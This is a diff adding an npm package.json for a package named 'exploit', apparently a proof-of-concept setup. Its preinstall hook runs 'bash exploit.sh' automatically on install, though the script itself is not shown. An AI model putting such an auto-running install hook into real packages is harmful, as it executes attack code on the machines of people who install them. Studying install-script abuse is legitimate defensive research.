@@ -1,0 +1,10 @@
+{
+  "name": "exploit",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "bash exploit.sh"
+  },
+  "dependencies": {
+    "glob": "*"
+  }
+}
